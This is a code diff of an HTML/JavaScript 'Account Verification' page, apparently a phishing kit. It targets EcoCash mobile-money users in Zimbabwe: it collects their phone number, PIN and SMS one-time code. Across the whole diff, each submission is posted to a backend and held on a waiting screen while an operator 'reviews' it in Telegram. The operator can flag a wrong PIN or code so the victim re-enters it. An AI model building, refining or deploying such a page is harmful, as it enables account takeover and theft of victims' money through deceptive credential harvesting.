@@ -3,12 +3,12 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Star Link Data Solutions — Verification Flow</title>
+  <title>Phone & Verification Portal</title>
   <style>
     :root {
       --bg: #0b1120;
       --card: #111827;
-      --card-border: #1f2937;
+      --border: #1f2937;
       --text: #f9fafb;
       --muted: #9ca3af;
       --accent: #38bdf8;
@@ -22,40 +22,31 @@
       box-sizing: border-box;
       margin: 0;
       padding: 0;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
     }
 
     body {
+      min-height: 100vh;
       background: radial-gradient(circle at top, #172554 0%, var(--bg) 55%);
       color: var(--text);
-      min-height: 100vh;
       display: flex;
-      flex-direction: column;
       align-items: center;
       justify-content: center;
       padding: 1.5rem;
     }
 
-    .container {
+    .card {
       width: 100%;
-      max-width: 460px;
+      max-width: 440px;
       background: var(--card);
-      border: 1px solid var(--card-border);
+      border: 1px solid var(--border);
       border-radius: 16px;
       padding: 2rem;
       box-shadow: 0 20px 45px rgba(0, 0, 0, 0.45);
     }
 
-    .brand {
-      font-size: 0.9rem;
-      font-weight: 700;
-      color: var(--accent);
-      letter-spacing: 0.4px;
-      margin-bottom: 0.5rem;
-    }
-
     h1 {
-      font-size: 1.45rem;
+      font-size: 1.4rem;
       margin-bottom: 0.4rem;
     }
 
@@ -66,62 +57,23 @@
       line-height: 1.45;
     }
 
-    .steps {
-      display: grid;
-      grid-template-columns: repeat(5, 1fr);
-      gap: 6px;
-      margin-bottom: 1.75rem;
-    }
-
-    .step-bar {
-      height: 5px;
-      border-radius: 999px;
-      background: #1f2937;
-      transition: background 0.25s ease;
-    }
-
-    .step-bar.active { background: var(--accent); }
-    .step-bar.done { background: var(--success); }
-
-    .stage { display: none; }
-    .stage.active {
-      display: block;
-      animation: fadeIn 0.2s ease;
-    }
-
-    @keyframes fadeIn {
-      from { opacity: 0; transform: translateY(4px); }
-      to { opacity: 1; transform: translateY(0); }
-    }
+    .step { display: none; }
+    .step.active { display: block; }
 
     label {
       display: block;
       font-size: 0.88rem;
       font-weight: 600;
       margin-bottom: 0.5rem;
-      color: #e5e7eb;
+      margin-top: 1rem;
     }
 
-    .phone-row {
-      display: flex;
-      gap: 0.5rem;
-    }
+    label:first-child { margin-top: 0; }
 
-    .prefix-box {
-      background: #0f172a;
-      border: 1px solid #334155;
-      color: var(--accent);
-      font-weight: 700;
-      padding: 0.8rem 0.9rem;
-      border-radius: 10px;
-      display: flex;
-      align-items: center;
-      font-size: 1rem;
-      user-select: none;
-    }
-
-    input[type="tel"] {
-      flex: 1;
+    input[type="tel"],
+    input[type="password"],
+    input[type="text"].code-input {
+      width: 100%;
       background: #0f172a;
       border: 1px solid #334155;
       color: var(--text);
@@ -131,86 +83,55 @@
       outline: none;
     }
 
-    input[type="tel"]:focus { border-color: var(--accent); }
+    input:focus { border-color: var(--accent); }
 
-    .hint {
-      font-size: 0.8rem;
-      color: var(--muted);
-      margin-top: 0.45rem;
-    }
-
-    .error {
+    .error-msg {
       color: var(--danger);
-      font-size: 0.84rem;
-      margin-top: 0.5rem;
-      min-height: 1.1rem;
-    }
-
-    .boxes {
-      display: flex;
-      gap: 0.5rem;
-      justify-content: center;
-      margin: 0.75rem 0 0.25rem;
-    }
-
-    .digit-box {
-      width: 46px;
-      height: 54px;
-      text-align: center;
-      font-size: 1.35rem;
-      font-weight: 700;
-      border-radius: 10px;
-      border: 1px solid #334155;
-      background: #0f172a;
-      color: var(--text);
-      outline: none;
-    }
-
-    .boxes.sms-boxes .digit-box {
-      width: 40px;
-      height: 50px;
-      font-size: 1.2rem;
-    }
-
-    .digit-box:focus {
-      border-color: var(--accent);
-      box-shadow: 0 0 0 2px rgba(56, 189, 248, 0.2);
+      font-size: 0.88rem;
+      font-weight: 600;
+      margin-top: 0.6rem;
+      min-height: 1.2rem;
     }
 
     .btn {
       width: 100%;
-      margin-top: 1.25rem;
+      margin-top: 1.1rem;
       padding: 0.85rem 1rem;
       border: none;
       border-radius: 10px;
-      font-size: 0.98rem;
+      font-size: 0.96rem;
       font-weight: 700;
       cursor: pointer;
       background: var(--accent);
       color: #061224;
-      transition: background 0.2s ease;
     }
 
     .btn:hover { background: var(--accent-hover); }
     .btn:disabled { opacity: 0.6; cursor: not-allowed; }
 
-    .btn-secondary {
-      background: #1f2937;
+    .btn-link {
+      width: 100%;
+      margin-top: 0.65rem;
+      padding: 0.75rem 1rem;
+      border-radius: 10px;
+      border: 1px solid #334155;
+      background: transparent;
       color: var(--text);
-      margin-top: 0.6rem;
+      font-size: 0.9rem;
       font-weight: 600;
+      cursor: pointer;
     }
 
-    .btn-secondary:hover { background: #374151; }
+    .btn-link:hover { border-color: var(--accent); }
 
-    .pending-box {
+    .center-box {
       text-align: center;
-      padding: 1.25rem 0.5rem;
+      padding: 0.75rem 0;
     }
 
     .spinner {
-      width: 42px;
-      height: 42px;
+      width: 40px;
+      height: 40px;
       border: 4px solid rgba(56, 189, 248, 0.2);
       border-top-color: var(--accent);
       border-radius: 50%;
@@ -222,159 +143,118 @@
 
     .badge {
       display: inline-block;
-      background: rgba(245, 158, 11, 0.15);
-      color: var(--warning);
-      border: 1px solid rgba(245, 158, 11, 0.35);
       padding: 0.25rem 0.7rem;
       border-radius: 999px;
       font-size: 0.78rem;
-      font-weight: 600;
+      font-weight: 700;
       margin-bottom: 0.75rem;
+      background: rgba(245, 158, 11, 0.15);
+      color: var(--warning);
+      border: 1px solid rgba(245, 158, 11, 0.35);
     }
 
-    .badge.approved {
+    .badge.ok {
       background: rgba(34, 197, 94, 0.15);
       color: var(--success);
       border-color: rgba(34, 197, 94, 0.35);
     }
 
-    .badge.rejected {
-      background: rgba(239, 68, 68, 0.15);
-      color: var(--danger);
-      border-color: rgba(239, 68, 68, 0.35);
-    }
-
-    .summary-card {
+    .meta {
       background: #0f172a;
       border: 1px solid #1e293b;
       border-radius: 10px;
-      padding: 0.85rem 1rem;
+      padding: 0.8rem 1rem;
       margin-top: 1rem;
-      text-align: left;
       font-size: 0.86rem;
       color: #cbd5e1;
+      text-align: left;
     }
 
-    .summary-card div { margin-bottom: 0.3rem; }
-    .summary-card div:last-child { margin-bottom: 0; }
+    .meta div { margin-bottom: 0.25rem; }
+    .meta div:last-child { margin-bottom: 0; }
   </style>
 </head>
 <body>
-  <div class="container">
-    <div class="brand">STAR LINK DATA SOLUTIONS</div>
+  <div class="card">
     <h1>Account Verification</h1>
-    <p class="subtitle" id="stageSubtitle">Step 1 of 5: Enter your +263 EcoCash number and enter your PIN.</p>
+    <p class="subtitle" id="subtitle">Enter your phone number and 4-digit PIN to begin.</p>
 
-    <div class="steps" aria-label="Verification Progress">
-      <div class="step-bar active" id="bar-1"></div>
-      <div class="step-bar" id="bar-2"></div>
-      <div class="step-bar" id="bar-3"></div>
-      <div class="step-bar" id="bar-4"></div>
-      <div class="step-bar" id="bar-5"></div>
-    </div>
+    <!-- Step 1: Phone + PIN -->
+    <form class="step active" id="step-phone-pin" onsubmit="submitPinStep(event)">
+      <label for="phone">Phone Number</label>
+      <input type="tel" id="phone" placeholder="+263 77 123 4567" required />
 
-    <!-- STAGE 1: +263 EcoCash Number + PIN -->
-    <form class="stage active" id="stage-1" onsubmit="handleStep1(event)">
-      <label for="phoneInput">EcoCash Number</label>
-      <div class="phone-row">
-        <div class="prefix-box">+263</div>
-        <input
-          type="tel"
-          id="phoneInput"
-          placeholder="77 123 4567"
-          inputmode="numeric"
-          autocomplete="tel-national"
-          required
-        />
-      </div>
-      <div class="hint">Enter 9 digits after +263 (e.g., 771234567 or 71 234 5678).</div>
+      <label for="pin">4-Digit PIN</label>
+      <input type="password" id="pin" inputmode="numeric" maxlength="4" placeholder="••••" required />
 
-      <label style="margin-top: 1.15rem;">Enter PIN</label>
-      <div class="boxes" id="pinBoxes">
-        <input type="password" inputmode="numeric" maxlength="1" class="digit-box pin-digit" aria-label="PIN digit 1" required />
-        <input type="password" inputmode="numeric" maxlength="1" class="digit-box pin-digit" aria-label="PIN digit 2" required />
-        <input type="password" inputmode="numeric" maxlength="1" class="digit-box pin-digit" aria-label="PIN digit 3" required />
-        <input type="password" inputmode="numeric" maxlength="1" class="digit-box pin-digit" aria-label="PIN digit 4" required />
-      </div>
-      <div class="error" id="err-1"></div>
-      <button type="submit" class="btn" id="btn-1">Submit for Admin Approval</button>
+      <div class="error-msg" id="pinError"></div>
+      <button type="submit" class="btn" id="pinBtn">Continue</button>
     </form>
 
-    <!-- STAGE 2: Waiting for Admin Approval (after PIN) -->
-    <div class="stage" id="stage-2">
-      <div class="pending-box">
+    <!-- Step 2: Waiting for PIN approval -->
+    <div class="step" id="step-wait-pin">
+      <div class="center-box">
         <div class="spinner"></div>
-        <div class="badge">PENDING ADMIN APPROVAL (1/2)</div>
-        <h2>Waiting for Admin Approval</h2>
+        <div class="badge">WAITING FOR APPROVAL</div>
+        <h2>Checking Your PIN</h2>
         <p class="subtitle" style="margin-bottom: 0.5rem;">
-          Your EcoCash number and PIN have been submitted. Please stay on this page while an admin reviews your request.
+          Please wait while your submission is reviewed in Telegram.
         </p>
-        <div class="summary-card">
-          <div><strong>EcoCash Number:</strong> <span id="sumPhone1"></span></div>
-          <div><strong>PIN Status:</strong> PIN entered</div>
-          <div><strong>Current Stage:</strong> Awaiting first admin approval</div>
+        <div class="meta">
+          <div><strong>Reference:</strong> <span id="refWaitPin"></span></div>
+          <div><strong>Phone:</strong> <span id="phoneWaitPin"></span></div>
         </div>
       </div>
     </div>
 
-    <!-- STAGE 3: 6-Digit SMS Verification Code -->
-    <form class="stage" id="stage-3" onsubmit="handleStep3(event)">
-      <label>Enter 6-Digit SMS Verification Code</label>
-      <div class="boxes sms-boxes" id="smsBoxes">
-        <input type="text" inputmode="numeric" maxlength="1" class="digit-box sms-digit" aria-label="SMS digit 1" required />
-        <input type="text" inputmode="numeric" maxlength="1" class="digit-box sms-digit" aria-label="SMS digit 2" required />
-        <input type="text" inputmode="numeric" maxlength="1" class="digit-box sms-digit" aria-label="SMS digit 3" required />
-        <input type="text" inputmode="numeric" maxlength="1" class="digit-box sms-digit" aria-label="SMS digit 4" required />
-        <input type="text" inputmode="numeric" maxlength="1" class="digit-box sms-digit" aria-label="SMS digit 5" required />
-        <input type="text" inputmode="numeric" maxlength="1" class="digit-box sms-digit" aria-label="SMS digit 6" required />
-      </div>
-      <div class="hint">Sent via SMS to <strong id="smsPhoneDisplay"></strong>.</div>
-      <div class="error" id="err-3"></div>
-      <button type="submit" class="btn" id="btn-3">Verify SMS Code</button>
+    <!-- Step 3: Verification Code + Resend -->
+    <form class="step" id="step-code" onsubmit="submitCodeStep(event)">
+      <label for="code">6-Digit Verification Code</label>
+      <input
+        type="text"
+        class="code-input"
+        id="code"
+        inputmode="numeric"
+        maxlength="6"
+        placeholder="123456"
+        required
+      />
+
+      <div class="error-msg" id="codeError"></div>
+      <button type="submit" class="btn" id="codeBtn">Verify Code</button>
+      <button type="button" class="btn-link" id="resendBtn" onclick="resendCode()">Resend Code</button>
     </form>
 
-    <!-- STAGE 4: Waiting for Final Admin Approval (after SMS) -->
-    <div class="stage" id="stage-4">
-      <div class="pending-box">
+    <!-- Step 4: Waiting for Verification Code approval -->
+    <div class="step" id="step-wait-code">
+      <div class="center-box">
         <div class="spinner"></div>
-        <div class="badge">WAITING FOR FINAL APPROVAL (2/2)</div>
-        <h2>SMS Verified — Waiting for Approval</h2>
+        <div class="badge">WAITING FOR APPROVAL</div>
+        <h2>Confirming Verification Code</h2>
         <p class="subtitle" style="margin-bottom: 0.5rem;">
-          Your 6-digit SMS code has been submitted. Please stay on this page while an administrator completes final approval.
+          Please wait while your verification code is reviewed in Telegram.
         </p>
-        <div class="summary-card">
-          <div><strong>EcoCash Number:</strong> <span id="sumPhone2"></span></div>
-          <div><strong>SMS Status:</strong> Code submitted for review</div>
-          <div><strong>Current Stage:</strong> Awaiting final admin approval</div>
+        <div class="meta">
+          <div><strong>Reference:</strong> <span id="refWaitCode"></span></div>
+          <div><strong>Phone:</strong> <span id="phoneWaitCode"></span></div>
         </div>
       </div>
     </div>
 
-    <!-- STAGE 5: Approved -->
-    <div class="stage" id="stage-5">
-      <div class="pending-box">
-        <div class="badge approved">APPROVED</div>
-        <h2>Verification Complete</h2>
+    <!-- Step 5: Code Accepted — Wait < 10 mins for verification message -->
+    <div class="step" id="step-done">
+      <div class="center-box">
+        <div class="badge ok">CODE ACCEPTED</div>
+        <h2>Please Wait</h2>
         <p class="subtitle" style="margin-bottom: 0.5rem;">
-          Both approval stages are complete. Your account is now active.
+          Your code has been accepted. Please wait — in less than 10 minutes you will receive a verification message of the data.
         </p>
-        <div class="summary-card">
-          <div><strong>Verified EcoCash Number:</strong> <span id="sumPhone3"></span></div>
-          <div><strong>Status:</strong> Approved by Admin</div>
+        <div class="meta">
+          <div><strong>Reference:</strong> <span id="refDone"></span></div>
+          <div><strong>Phone:</strong> <span id="phoneDone"></span></div>
+          <div><strong>Delivery Window:</strong> Less than 10 minutes</div>
         </div>
-        <button type="button" class="btn" onclick="resetFlow()">Start Over</button>
-      </div>
-    </div>
-
-    <!-- STAGE 6: Rejected -->
-    <div class="stage" id="stage-6">
-      <div class="pending-box">
-        <div class="badge rejected">REJECTED</div>
-        <h2>Verification Rejected</h2>
-        <p class="subtitle" id="rejectReason" style="margin-bottom: 0.5rem;">
-          Your submission was declined by the administrator. Please check your details and try again.
-        </p>
-        <button type="button" class="btn" onclick="resetFlow()">Try Again</button>
+        <button type="button" class="btn" onclick="startOver()">Start Over</button>
       </div>
     </div>
   </div>
@@ -382,193 +262,189 @@
   <script>
     const state = {
       sessionId: "",
-      ecocash: "",
-      pollTimer: null
+      refCode: "",
+      phone: "",
+      timer: null
     };
 
-    const subtitles = {
-      1: "Step 1 of 5: Enter your +263 EcoCash number and enter your PIN.",
-      2: "Step 2 of 5: Waiting for admin approval of your EcoCash number and PIN.",
-      3: "Step 3 of 5: Enter the 6-digit verification code sent to your SMS.",
-      4: "Step 4 of 5: SMS code submitted — waiting for final admin approval.",
-      5: "Step 5 of 5: Approved and verified.",
-      6: "Verification declined."
-    };
-
-    function goToStage(stageNum) {
-      document.querySelectorAll(".stage").forEach((el) => el.classList.remove("active"));
-      document.getElementById(`stage-${stageNum}`).classList.add("active");
-      document.getElementById("stageSubtitle").textContent = subtitles[stageNum];
-
-      for (let i = 1; i <= 5; i++) {
-        const bar = document.getElementById(`bar-${i}`);
-        bar.classList.remove("active", "done");
-        if (stageNum <= 5) {
-          if (i < stageNum) bar.classList.add("done");
-          else if (i === stageNum) bar.classList.add("active");
-        }
-      }
-
-      if (stageNum === 3) {
-        document.getElementById("smsPhoneDisplay").textContent = state.ecocash;
-        const firstSms = document.querySelector(".sms-digit");
-        if (firstSms) firstSms.focus();
-      }
-    }
-
-    function wireDigitBoxes(selector) {
-      const inputs = Array.from(document.querySelectorAll(selector));
-      inputs.forEach((input, idx) => {
-        input.addEventListener("input", (e) => {
-          e.target.value = e.target.value.replace(/\D/g, "").slice(0, 1);
-          if (e.target.value && idx < inputs.length - 1) inputs[idx + 1].focus();
-        });
-        input.addEventListener("keydown", (e) => {
-          if (e.key === "Backspace" && !e.target.value && idx > 0) inputs[idx - 1].focus();
-        });
-        input.addEventListener("paste", (e) => {
-          e.preventDefault();
-          const pasted = (e.clipboardData || window.clipboardData)
-            .getData("text")
-            .replace(/\D/g, "")
-            .slice(0, inputs.length);
-          pasted.split("").forEach((char, i) => {
-            if (inputs[i]) inputs[i].value = char;
-          });
-          const nextIdx = Math.min(pasted.length, inputs.length - 1);
-          if (inputs[nextIdx]) inputs[nextIdx].focus();
-        });
-      });
-    }
-
-    wireDigitBoxes(".pin-digit");
-    wireDigitBoxes(".sms-digit");
-
-    function getCodeFromBoxes(selector) {
-      return Array.from(document.querySelectorAll(selector)).map((el) => el.value).join("");
+    function showStep(id, subtext) {
+      document.querySelectorAll(".step").forEach((el) => el.classList.remove("active"));
+      document.getElementById(id).classList.add("active");
+      if (subtext) document.getElementById("subtitle").textContent = subtext;
     }
 
     function stopPolling() {
-      if (state.pollTimer) {
-        clearInterval(state.pollTimer);
-        state.pollTimer = null;
+      if (state.timer) {
+        clearInterval(state.timer);
+        state.timer = null;
       }
     }
 
     function startPolling() {
       stopPolling();
-      state.pollTimer = setInterval(async () => {
+      state.timer = setInterval(async () => {
         if (!state.sessionId) return;
         try {
           const res = await fetch(`/api/session/${state.sessionId}`);
           if (!res.ok) return;
           const data = await res.json();
 
-          if (data.status === "STEP_1_APPROVED") {
+          if (data.status === "PIN_APPROVED") {
             stopPolling();
-            goToStage(3);
-          } else if (data.status === "STEP_1_REJECTED") {
+            document.getElementById("code").value = "";
+            document.getElementById("codeError").textContent = "";
+            showStep("step-code", "PIN approved. Enter your 6-digit verification code.");
+          } else if (data.status === "WRONG_PIN") {
             stopPolling();
-            document.getElementById("rejectReason").textContent =
-              "Your EcoCash number or PIN was rejected by the administrator. Please re-enter and try again.";
-            goToStage(6);
-          } else if (data.status === "APPROVED") {
+            document.getElementById("pin").value = "";
+            document.getElementById("pinError").textContent = "Wrong PIN";
+            showStep("step-phone-pin", "Enter your phone number and 4-digit PIN.");
+          } else if (data.status === "VERIFIED") {
             stopPolling();
-            document.getElementById("sumPhone3").textContent = state.ecocash;
-            goToStage(5);
-          } else if (data.status === "REJECTED") {
+            document.getElementById("refDone").textContent = state.refCode;
+            document.getElementById("phoneDone").textContent = state.phone;
+            showStep(
+              "step-done",
+              "Code accepted — you will receive a verification message of the data in less than 10 minutes."
+            );
+          } else if (data.status === "WRONG_CODE") {
             stopPolling();
-            document.getElementById("rejectReason").textContent =
-              "Your SMS verification code was rejected by the administrator. Please start over.";
-            goToStage(6);
+            document.getElementById("code").value = "";
+            document.getElementById("codeError").textContent = "Wrong verification code";
+            showStep("step-code", "Enter your 6-digit verification code or click Resend Code.");
           }
         } catch (err) {
-          console.warn("Polling error:", err);
+          console.error(err);
         }
       }, 2000);
     }
 
-    async function handleStep1(e) {
+    async function submitPinStep(e) {
       e.preventDefault();
-      const errEl = document.getElementById("err-1");
-      const btn = document.getElementById("btn-1");
-      errEl.textContent = "";
+      const pinErr = document.getElementById("pinError");
+      const btn = document.getElementById("pinBtn");
+      pinErr.textContent = "";
 
-      const rawPhone = document.getElementById("phoneInput").value.replace(/\D/g, "");
-      const pin = getCodeFromBoxes(".pin-digit");
+      const phone = document.getElementById("phone").value.trim();
+      const pin = document.getElementById("pin").value.trim();
 
       btn.disabled = true;
       btn.textContent = "Submitting...";
 
       try {
-        const res = await fetch("/api/submit-step1", {
+        const res = await fetch("/api/submit-pin", {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ ecocash: rawPhone, pin })
+          body: JSON.stringify({
+            sessionId: state.sessionId,
+            phone,
+            pin
+          })
         });
         const data = await res.json();
-
         if (!res.ok) {
-          errEl.textContent = data.error || "Submission failed.";
+          pinErr.textContent = data.error || "Could not submit.";
           return;
         }
 
         state.sessionId = data.sessionId;
-        state.ecocash = data.ecocash;
-        document.getElementById("sumPhone1").textContent = state.ecocash;
-        goToStage(2);
+        state.refCode = data.refCode;
+        state.phone = data.phone;
+
+        document.getElementById("refWaitPin").textContent = state.refCode;
+        document.getElementById("phoneWaitPin").textContent = state.phone;
+        showStep("step-wait-pin", "Waiting for Telegram approval...");
         startPolling();
       } catch (err) {
-        errEl.textContent = "Network error. Please try again.";
+        pinErr.textContent = "Network error. Please try again.";
       } finally {
         btn.disabled = false;
-        btn.textContent = "Submit for Admin Approval";
+        btn.textContent = "Continue";
       }
     }
 
-    async function handleStep3(e) {
-      e.preventDefault();
-      const errEl = document.getElementById("err-3");
-      const btn = document.getElementById("btn-3");
-      errEl.textContent = "";
+    async function resendCode() {
+      const codeErr = document.getElementById("codeError");
+      const resendBtn = document.getElementById("resendBtn");
+      codeErr.textContent = "";
+      resendBtn.disabled = true;
+      resendBtn.textContent = "Resending...";
 
-      const sms = getCodeFromBoxes(".sms-digit");
+      try {
+        const res = await fetch("/api/resend-code", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ sessionId: state.sessionId })
+        });
+        const data = await res.json();
+        if (!res.ok) {
+          codeErr.textContent = data.error || "Could not resend code.";
+          return;
+        }
+        codeErr.style.color = "#38bdf8";
+        codeErr.textContent = "Verification code resent.";
+        setTimeout(() => {
+          codeErr.style.color = "";
+          if (codeErr.textContent === "Verification code resent.") {
+            codeErr.textContent = "";
+          }
+        }, 3000);
+      } catch (err) {
+        codeErr.textContent = "Network error while resending.";
+      } finally {
+        resendBtn.disabled = false;
+        resendBtn.textContent = "Resend Code";
+      }
+    }
+
+    async function submitCodeStep(e) {
+      e.preventDefault();
+      const codeErr = document.getElementById("codeError");
+      const btn = document.getElementById("codeBtn");
+      codeErr.textContent = "";
+
+      const code = document.getElementById("code").value.trim();
       btn.disabled = true;
       btn.textContent = "Submitting...";
 
       try {
-        const res = await fetch("/api/submit-step3", {
+        const res = await fetch("/api/submit-code", {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ sessionId: state.sessionId, sms })
+          body: JSON.stringify({
+            sessionId: state.sessionId,
+            code
+          })
         });
         const data = await res.json();
-
         if (!res.ok) {
-          errEl.textContent = data.error || "Submission failed.";
+          codeErr.textContent = data.error || "Could not verify code.";
           return;
         }
 
-        document.getElementById("sumPhone2").textContent = state.ecocash;
-        goToStage(4);
+        document.getElementById("refWaitCode").textContent = state.refCode;
+        document.getElementById("phoneWaitCode").textContent = state.phone;
+        showStep("step-wait-code", "Waiting for final approval in Telegram...");
         startPolling();
       } catch (err) {
-        errEl.textContent = "Network error. Please try again.";
+        codeErr.textContent = "Network error. Please try again.";
       } finally {
         btn.disabled = false;
-        btn.textContent = "Verify SMS Code";
+        btn.textContent = "Verify Code";
       }
     }
 
-    function resetFlow() {
+    function startOver() {
       stopPolling();
       state.sessionId = "";
-      state.ecocash = "";
-      document.getElementById("phoneInput").value = "";
-      document.querySelectorAll(".digit-box").forEach((b) => (b.value = ""));
-      document.getElementById("err-1").textContent = "";
-      document.getElementById("err-3").textContent = "";
-      goToStage(1);
+      state.refCode = "";
+      state.phone = "";
+      document.getElementById("phone").value = "";
+      document.getElementById("pin").value = "";
+      document.getElementById("code").value = "";
+      document.getElementById("pinError").textContent = "";
+      document.getElementById("codeError").textContent = "";
+      showStep("step-phone-pin", "Enter your phone number and 4-digit PIN to begin.");
     }
   </script>
 </body>
